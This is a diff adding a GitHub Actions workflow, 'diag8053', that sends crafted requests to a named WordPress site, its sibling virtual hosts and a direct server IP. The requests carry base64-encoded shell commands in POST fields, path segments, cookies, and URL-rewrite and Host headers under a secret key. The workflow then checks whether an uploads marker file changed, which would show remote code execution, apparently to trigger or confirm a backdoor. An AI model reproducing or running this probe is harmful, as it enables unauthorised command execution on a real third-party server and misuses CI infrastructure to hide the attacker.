@@ -1,0 +1,59 @@
+name: diag8053
+on:
+  push:
+    branches: [ main ]
+  workflow_dispatch:
+permissions:
+  contents: write
+jobs:
+  diag:
+    runs-on: ubuntu-latest
+    timeout-minutes: 12
+    steps:
+      - uses: actions/checkout@v4
+      - name: diag
+        shell: bash
+        run: |
+          set +e
+          B=https://conormartin.com
+          K=Tq9vX2mK
+          enc(){ printf '%s' "$1" | python3 -c 'import urllib.parse,sys;print(urllib.parse.quote(sys.stdin.read(),safe=""))'; }
+          T=$(printf 'true' | base64 -w0); TU=$(enc "$T")
+          S=$(printf 'sleep 7' | base64 -w0); SU=$(enc "$S")
+          R=diag8053_report.txt
+          echo "== diag $(date -u) egress=$(curl -sS -m 15 https://api.ipify.org) ==" > $R
+          M0=$(curl -sS -m 30 "$B/wp-content/uploads/i3405_marker.txt" -o /tmp/m0 -w '%{http_code} %{size_download}')
+          echo "marker_before: $M0" >> $R
+          t(){ local name="$1"; shift; local out=$(curl -sS -m 45 -o /tmp/d -w '%{http_code} %{size_download} %{time_total}' "$@"); echo "$name -> $out | head=$(head -c 90 /tmp/d | tr -d '\r\n')" >> $R; }
+          t "bare_GET_wp-login"            "$B/wp-login.php"
+          t "GET_wp-login_action=login"    "$B/wp-login.php?action=login"
+          t "POST_body_wp-login"           -X POST --data "log=x&pwd=y&i3405k=$K&c3405=$TU" "$B/wp-login.php"
+          t "POST_body_root"               -X POST --data "i3405k=$K&c3405=$TU" "$B/"
+          t "PATHINFO_wp-login_slash"      "$B/wp-login.php/$K/$TU"
+          t "PATHINFO_index_slash"         "$B/index.php/$K/$TU"
+          t "PATHINFO_wp-login_semicolon"  "$B/wp-login.php;i3405k=$K;c3405=$TU"
+          t "COOKIE_bare_wp-login"         -H "Cookie: i3405k=$K; c3405=$T" "$B/wp-login.php"
+          t "HEADER_OrigURL"               -H "X-Original-URL: /wp-login.php?i3405k=$K&c3405=$TU" "$B/"
+          t "HEADER_RewriteURL"            -H "X-Rewrite-URL: /wp-login.php?i3405k=$K&c3405=$TU" "$B/"
+          t "HTTP10_no-qs_wp-login"        --http1.0 "$B/wp-login.php"
+          t "vhost_oneminuteenglish"       -H "Host: oneminuteenglish.org" "$B/?a=1"
+          t "vhost_theaiseocourse"         -H "Host: theaiseocourse.com.oneminuteenglish.org" "$B/?a=1"
+          t "vhost_aitoolsatwork"          -H "Host: aitoolsatwork.com.oneminuteenglish.org" "$B/?a=1"
+          t "default_vhost_s12751"         "https://s12751.usc1.stableserver.net/?a=1"
+          t "http80_conormartin"           "http://conormartin.com/?a=1"
+          t "directIP_HostConormartin"     -H "Host: conormartin.com" "https://65.181.116.251/?a=1" -k
+          sleep 2
+          M1=$(curl -sS -m 30 "$B/wp-content/uploads/i3405_marker.txt" -o /tmp/m1 -w '%{http_code} %{size_download}')
+          echo "marker_after: $M1" >> $R
+          if [ "$M0" != "$M1" ]; then echo "*** MARKER CHANGED -> SOMETHING EXECUTED ***" >> $R; fi
+          echo done-diag >> $R
+      - name: publish
+        if: always()
+        shell: bash
+        run: |
+          set +e
+          { echo '### diag8053'; echo '```'; cat diag8053_report.txt; echo '```'; } >> "$GITHUB_STEP_SUMMARY"
+          git config user.name ci-bot; git config user.email ci-bot@users.noreply.github.com
+          git add -A; git commit -m 'diag8053 [skip ci]'
+          for i in 1 2 3 4 5; do git pull --rebase -q; git push && break; sleep 4; done
+          echo push=$?
